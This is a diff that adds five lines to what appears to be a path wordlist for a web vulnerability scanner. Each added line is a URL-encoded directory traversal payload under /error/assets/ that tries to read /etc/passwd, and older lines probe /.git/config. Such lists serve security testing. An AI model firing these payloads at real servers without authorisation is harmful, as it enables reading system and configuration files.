@@ -75,3 +75,8 @@
 /.git/config
 /{{rand_base(8)}}
 /{{proxy}}/..%2f..%2f..%2f..%2f..%2f..%2f..%2f..%2fetc%2fpasswd
+/error/assets/%2fetc%2fpasswd
+/error/assets/%2e%2e%2f%2e%2e%2f%2e%2e%2f%2e%2e%2f%2e%2e%2f%2e%2e%2f%2e%2e%2f%2e%2e%2f%2e%2e%2fetc%2fpasswd
+/error/assets/%2e%2e%2f%2e%2e%2f%2e%2e%2f%2e%2e%2f%2e%2e%2f%2e%2e%2f%2e%2e%2f%2e%2e%2f%2e%2e%2f%2e%2e%2fetc%2fpasswd
+/error/assets/%2e%2e%2f%2e%2e%2f%2e%2e%2f%2e%2e%2f%2e%2e%2f%2e%2e%2f%2e%2e%2f%2e%2e%2f%2e%2e%2f%2e%2e%2f%2e%2e%2fetc%2fpasswd
+/error/assets/%2e%2e%2f%2e%2e%2f%2e%2e%2f%2e%2e%2f%2e%2e%2f%2e%2e%2f%2e%2e%2f%2e%2e%2f%2e%2e%2f%2e%2e%2f%2e%2e%2f%2e%2e%2fetc%2fpasswd
